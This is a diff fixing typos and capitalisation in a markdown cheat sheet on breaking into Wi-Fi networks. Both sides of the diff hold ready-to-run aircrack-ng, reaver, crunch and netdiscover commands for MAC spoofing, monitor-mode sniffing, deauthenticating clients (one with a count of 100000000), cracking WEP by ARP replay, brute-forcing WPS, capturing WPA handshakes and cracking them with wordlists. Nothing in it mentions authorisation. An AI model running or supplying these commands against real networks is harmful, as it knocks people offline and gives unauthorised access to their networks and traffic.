@@ -8,14 +8,14 @@
 
 ***ifconfig*** : This command lists all the interfaces
 
-When in monotor mode Check MAC Address using ifconfig command in unspec section (First 6 between -, replace - with :)
+When in monitor mode Check MAC Address using ifconfig command in unspec section (First 6 between -, replace - with :)
 
 **How to change MAC Address (To change wlan0 MAC Address) :-**
 
 ```
-Ifconfig wlan0 down
-Ifconfig wlan0 hw ether 00:11:22:33:44:55 (New MAC Address)
-Ifconfig wlan0 upa
+ifconfig wlan0 down
+ifconfig wlan0 hw ether 00:11:22:33:44:55 (New MAC Address)
+ifconfig wlan0 up
 ```
 
 MAC Address will revert back to original when machine will restart
@@ -32,10 +32,10 @@ MAC Address will revert back to original when machine will restart
 **How to change to Monitor Mode :-**
 
 ```
-Ifconfig wlan0 down
-Airmon-ng check kill
-Iwconfig wlan0 mode monitor
-Iwconfig wlan0 up
+ifconfig wlan0 down
+airmon-ng check kill
+iwconfig wlan0 mode monitor
+iwconfig wlan0 up
 ```
 
 <hr>
@@ -44,24 +44,24 @@ Iwconfig wlan0 up
 
 **Packet Sniffing Basics**
 
-```Airodump-ng mon0``` (mon0 can be wlan0, or anything)  
+```airodump-ng mon0``` (mon0 can be wlan0, or anything)  
 Above command will capture all packets within the range.
 
 To sniff 5GHz band also  
-```Airodump-ng --band a mon0``` (```--band abg``` (For both 2.4 and 5 GHZ network))
+```airodump-ng --band a mon0``` (```--band abg``` (For both 2.4 and 5 GHZ network))
 
 **Targetted Packet Sniffing**
 
-```Airodump-ng --bssid 00:11:22:33:44:55 --channel 2 --write test mon0```
+```airodump-ng --bssid 00:11:22:33:44:55 --channel 2 --write test mon0```
 
 <hr>
 
 ## Deauthentication Attack (Disconnecting any device from the network)
 
-```Aireplay-ng -deauth 100000000 -a 00:11:22:33:44:55 -c 11:33:55:44:33:33 mon0 -a (network mac address) -c (client mac address)```  
+```aireplay-ng --deauth 100000000 -a 00:11:22:33:44:55 -c 11:33:55:44:33:33 mon0 -a (network mac address) -c (client mac address)```  
 
 If above command gives some issue run this command also in other terminal.  
-```Airodump-ng --bssid 00:11:22:33:44:55 --channel 2 mon0```
+```airodump-ng --bssid 00:11:22:33:44:55 --channel 2 mon0```
 
 <hr>
 
@@ -77,12 +77,12 @@ IV is attached in pain text with packet, which makes it easy to crack.
 
 ## WEP Cracking Basics :-
 
-Capture a large number of packets/IVs using airdump-ng  
+Capture a large number of packets/IVs using airodump-ng  
 Analyse the captured IVs and crack the key using aircrack-ng
 
 ```
-Airodump-ng --bssid 00:11:22:33:44:55 --channel 1 --write basic_wep mon0
-Aircrack-ng basic_wep-01.cap (saved file with captured data)
+airodump-ng --bssid 00:11:22:33:44:55 --channel 1 --write basic_wep mon0
+aircrack-ng basic_wep-01.cap (saved file with captured data)
 ```
 
 We require busy network for capture more and more data (airodump command)  
@@ -97,22 +97,22 @@ Password = 1212454512
 ## WEP Cracking Face Authentication Attack | ARP Request Replay Attack
 
 To overcome the problem for generating many packets even when network is not buys.  
-```Airodump-ng --bssid 00:11:22:33:44:55 --channel 6 --write arpreplay mon0```
+```airodump-ng --bssid 00:11:22:33:44:55 --channel 6 --write arpreplay mon0```
 
 To associate with a network  we use a program called aireplay-ng  
-```Aireplay-ng --fakeauth 0 -a 00:11:22:33:44:55 -h 88:88:88:88:88:88 mon0 -h``` require mac address of our wireless adapter
+```aireplay-ng --fakeauth 0 -a 00:11:22:33:44:55 -h 88:88:88:88:88:88 mon0 -h``` require mac address of our wireless adapter
 
 Associte with network 2-3 during the whole progress  
-```Aireplay-ng --fakeauth 0 -a 00:11:22:33:44:55 -h 88:88:88:88:88:88 mon0```
+```aireplay-ng --fakeauth 0 -a 00:11:22:33:44:55 -h 88:88:88:88:88:88 mon0```
 
 ARP replay attack command :  
 ```
-Aireplay-ng --arpreplay -b 00:11:22:33:44:55 -h 88:88:88:88:88:88 mon0
-Aireplay-ng --fakeauth 0 -a 00:11:22:33:44:55 -h 88:88:88:88:88:88 mon0
+aireplay-ng --arpreplay -b 00:11:22:33:44:55 -h 88:88:88:88:88:88 mon0
+aireplay-ng --fakeauth 0 -a 00:11:22:33:44:55 -h 88:88:88:88:88:88 mon0
 ```
 
 Crack the password :  
-```Aircrack-ng arpreplay-01.cap``` (saved file with captured data)
+```aircrack-ng arpreplay-01.cap``` (saved file with captured data)
 
 
 The above command will return the key and ascii. Just remove colon from the received key. That’s the password for WEP network.
@@ -130,7 +130,7 @@ Use program reaver for brute forcing and give us the key:
 ```reaver --bssid 00:11:22:33:44:55 --channel 1 --interface mon0 -vvv --no-associate```
 
 Associate manualy with target network after every 30 sec:  
-```Aireplay-ng --fakeauth 30 -a 00:11:22:33:44:55 -h 88:88:88:88:88:88 mon0```
+```aireplay-ng --fakeauth 30 -a 00:11:22:33:44:55 -h 88:88:88:88:88:88 mon0```
 
 The above will crack wps pin as well wpa psk password
 
@@ -139,13 +139,13 @@ The above will crack wps pin as well wpa psk password
 ## Capturing the Handshake
 
 Capture and Save packets in a file  
-```Airodump-ng --bssid 00:11:22:33:44:55 --channel 1 --write wpa_handshake mon0```
+```airodump-ng --bssid 00:11:22:33:44:55 --channel 1 --write wpa_handshake mon0```
 
 - Handshake will be done only when a client connects to a network.
 - So we can run a deauthentication attack to disconnect a connected client, after we stop the attack
 - The client will again connect to the network and we can capture the handshake
 
-```Aireplay-ng -deauth 4 -a 00:11:22:33:44:55 -c 11:33:55:44:33:33 mon0```
+```aireplay-ng --deauth 4 -a 00:11:22:33:44:55 -c 11:33:55:44:33:33 mon0```
 
 <hr>
 
@@ -161,16 +161,16 @@ crunch 6 8 abc12 -o test.txt
 
 If we know password start with a and end with b
 
-```Curch 6 6 abc12 -o test.txt -t a@@@@b```
+```crunch 6 6 abc12 -o test.txt -t a@@@@b```
 
 **Cracking WPA & WPA2 Using a WordList :-**
 
-```Aircrack-ng wpa_handshake-01.cap -w test.txt```
+```aircrack-ng wpa_handshake-01.cap -w test.txt```
 
 **Discovering Devices Connected to the Same Network :-**  
 Using netdiscover
 
-```Netdiscover -r 10.0.2.1/24 (It means 10.0.2.0 - 10.0.2.254 all)```
+```netdiscover -r 10.0.2.1/24 (It means 10.0.2.0 - 10.0.2.254 all)```
 
 **Gathering Sensitive Info About Connected Devices (Device Name, Ports....etc) :-**  
 Using nmap and zenmap (GUI version of nmap)
